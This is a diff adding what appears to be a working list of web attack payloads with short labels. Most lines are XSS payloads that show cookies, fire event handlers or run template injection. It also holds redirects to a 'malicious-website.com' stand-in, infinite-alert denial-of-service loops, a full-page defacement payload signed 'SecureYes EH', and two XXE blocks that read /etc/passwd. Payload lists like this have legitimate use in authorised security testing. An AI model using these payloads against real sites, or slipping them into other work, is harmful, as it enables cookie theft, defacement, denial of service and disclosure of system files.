@@ -1,0 +1,100 @@
+<script> alert('You are Hacked, HAHAHAHAHAHAHAHA') </script> simple payload to xss...you can also add prefix ">
+<script> prompt('You are Hacked, Secureyes!!!!') </script>
+<a href="https://www.facebook.com/"> Click here </a> redirection payload
+<script>document.body.innerHTML = 'You are Hacked, HAHAHAHAHAHAHAHA';</script> dom xxs payload
+<script>window.location.href = 'https://malicious-website.com';</script> redirection by dom
+<script>document.body.innerHTML = 'Hacked';</script> dom reflective
+"><svg onload=alert(1)>
+"><svg onload=prompt(1)>
+<script>alert(document.cookie);alert('You are Hacked, HAHAHAHAHAHAHAHA');</script>
+<script>prompt(document.cookie);prompt('You are Hacked, HAHAHAHAHAHAHAHA');</script>
+<iframe src="https://www.facebook.com/" width="100" height="100"></iframe>
+
+<style>
+div {
+background-image: url('http://www.deepeddy.net/img/deepeddyfish.gif');
+}
+</style>
+
+<script>
+while (true) {
+  alert("Denial of Service: You can't close this page!");
+}
+</script>
+
+<script>
+while (true) {
+  prompt("Denial of Service: You can't close this page!");
+}
+</script>
+
+
+<style>h1 {color:red;}</style><h1>This is a heading</h1>
+ 
+<?xml version="1.0" encoding="UTF-8"?>
+	<!DOCTYPE foo [
+		<!ELEMENT foo ANY >
+		<!ENTITY xxe SYSTEM "file:///etc/passwd" >]>
+<foo>&xxe;</foo>
+
+
+<?xml version="1.0" encoding="UTF-8"?>
+	<!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]
+>
+	<foo>&xxe;
+	</foo>
+
+<img src=x onerror="document.body.style.backgroundColor='black';
+document.body.style.color='lime';document.body.style.fontFamily='Courier New, monospace';
+document.body.style.textAlign='center';document.body.style.paddingTop='10%';
+document.body.innerHTML='<h1>Defaced by SecureYes EH! hahahahahahah</h1>
+<img src=\'https://media.giphy.com/media/l0MYt5jPR6QX5pnqM/giphy.gif\' alt=\'Hacked GIF\' style=\'margin-top:20px; 
+max-width:300px; width:80%;\'>';">
+
+
+
+
+
+
+XSS payload
+
+""-prompt(1)-""
+javascript:alert(87438)
+<img src="#" onmouseover="alert('XSS')">
+<a href="#" onmouseover="alert(document.cookie)">Hover me</a>
+<a href="#" onmouseover="alert(XSS)">Hover me</a>
+<svg><circle cx="50" cy="50" r="40" fill="orange"/></svg>
+
+<svg><script>console.log("SVG injected")</script></svg>
+<svg onload="console.log('SVG onload fired')"></svg>
+<h1 <script>"XSS"</script>>Hello</h1>
+
+&lt;img src=x onerror=alert('XSS')&gt;
+<a href="javascript:alert('XSS')">Click me</a>
+{{constructor.constructor('alert("XSS")')()}}
+<img src=x onerror=alert('XSS')>
+<div onpointerover="alert('XSS via pointer!')">
+  Hover over me
+</div>
+<img src="x" onpointerdown="alert('Pointer XSS!')">
+<meta http-equiv="refresh" content="2;url=javascript:alert('XSS via redirect')">
+<img src=x onerror="setTimeout(function(){alert('Delayed XSS')},2000)">
+<marquee>Scrolling text!</marquee>
+<marquee onstart="alert('XSS via marquee start!')">Hover me</marquee>
+<img src=x onerror="setTimeout(function(){window.location='https://example.com'},2000)">
+
+
+<img src=x onerror="document.body.style.backgroundColor='black';
+
+document.body.style.color='lime';document.body.style.fontFamily='Courier New, monospace';
+
+document.body.style.textAlign='center';document.body.style.paddingTop='10%';
+
+document.body.innerHTML='<h1>Defaced by SecureYes EH! hahahahahahah</h1>
+<img src=\'https://media.giphy.com/media/l0MYt5jPR6QX5pnqM/giphy.gif\' alt=\'Hacked GIF\' style=\'margin-top:20px; 
+
+max-width:300px; width:80%;\'>';">
+ 
+
+
+
